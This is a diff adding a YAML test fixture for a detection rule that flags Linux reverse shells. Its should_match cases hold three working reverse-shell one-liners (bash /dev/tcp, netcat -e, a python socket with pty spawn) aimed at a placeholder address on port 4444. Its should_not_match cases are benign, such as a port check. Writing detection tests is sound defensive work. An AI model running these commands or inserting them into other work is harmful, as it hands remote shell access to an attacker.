@@ -1,0 +1,28 @@
+rule_id: 0d8a76b1-f04d-4918-be1b-624ecd9f9d46
+should_match:
+  - name: bash /dev/tcp
+    event:
+      logsource: {product: linux, category: process_creation}
+      Image: /usr/bin/bash
+      CommandLine: "bash -c 'bash -i >& /dev/tcp/203.0.113.50/4444 0>&1'"
+  - name: netcat -e
+    event:
+      logsource: {product: linux, category: process_creation}
+      Image: /usr/bin/nc
+      CommandLine: 'nc 203.0.113.50 4444 -e /bin/sh'
+  - name: python socket one-liner
+    event:
+      logsource: {product: linux, category: process_creation}
+      Image: /usr/bin/python3
+      CommandLine: "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"203.0.113.50\",4444));pty.spawn(\"/bin/sh\")'"
+should_not_match:
+  - name: netcat port check
+    event:
+      logsource: {product: linux, category: process_creation}
+      Image: /usr/bin/nc
+      CommandLine: 'nc -zv db.internal 5432'
+  - name: same command line on a Windows host (logsource gate)
+    event:
+      logsource: {product: windows, category: process_creation}
+      Image: 'C:\Program Files\Git\usr\bin\bash.exe'
+      CommandLine: "bash -c 'cat < /dev/tcp/127.0.0.1/80'"
